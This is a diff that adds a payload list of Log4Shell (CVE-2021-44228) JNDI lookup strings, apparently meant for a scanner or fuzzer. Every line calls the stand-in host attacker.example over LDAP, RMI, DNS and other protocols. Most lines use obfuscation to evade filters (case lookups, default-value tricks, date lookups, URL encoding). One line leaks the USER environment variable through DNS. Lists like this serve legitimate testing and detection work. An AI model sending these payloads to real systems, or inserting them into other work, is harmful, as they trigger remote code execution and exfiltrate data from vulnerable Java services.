@@ -1,0 +1,19 @@
+# Log4Shell (CVE-2021-44228) lookups. One payload per line; lines starting
+# with "# " are comments.
+${jndi:ldap://attacker.example/a}
+${jndi:ldaps://attacker.example/a}
+${jndi:rmi://attacker.example/a}
+${jndi:dns://attacker.example/a}
+${jndi:iiop://attacker.example/a}
+${jndi:corba://attacker.example/a}
+${jndi:nis://attacker.example/a}
+${jndi:http://attacker.example/a}
+${${lower:j}ndi:ldap://attacker.example/a}
+${${upper:j}${upper:n}${upper:d}${upper:i}:ldap://attacker.example/a}
+${${::-j}${::-n}${::-d}${::-i}:ldap://attacker.example/a}
+${${env:NaN:-j}ndi${env:NaN:-:}ldap://attacker.example/a}
+${jndi:${lower:l}${lower:d}a${lower:p}://attacker.example/a}
+${${date:'j'}${date:'n'}${date:'d'}${date:'i'}:ldap://attacker.example/a}
+%24%7Bjndi%3Aldap%3A%2F%2Fattacker.example%2Fa%7D
+${jndi:ldap://${env:USER}.attacker.example/a}
+${${sys:foo:-j}ndi:ldap://attacker.example/a}
